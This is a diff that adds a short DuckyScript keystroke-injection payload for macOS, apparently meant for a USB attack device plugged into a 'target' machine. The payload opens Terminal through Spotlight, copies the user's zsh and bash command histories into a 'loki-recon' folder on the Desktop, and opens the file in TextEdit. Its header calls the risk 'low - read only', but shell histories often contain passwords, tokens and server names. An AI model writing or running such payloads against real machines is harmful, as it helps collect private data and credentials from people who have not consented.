@@ -1,0 +1,14 @@
+REM TITLE: Copies the zsh and bash command history to ~/Desktop/loki-recon and opens it
+REM OS: macOS
+REM RISK: low - read only
+REM REQUIRES: macOS Terminal
+REM USAGE: arm + run on the target
+DELAY 600
+GUI SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN mkdir -p ~/Desktop/loki-recon
+STRINGLN cat ~/.zsh_history ~/.bash_history > ~/Desktop/loki-recon/shell-history.txt 2>/dev/null
+STRINGLN open -a TextEdit ~/Desktop/loki-recon/shell-history.txt
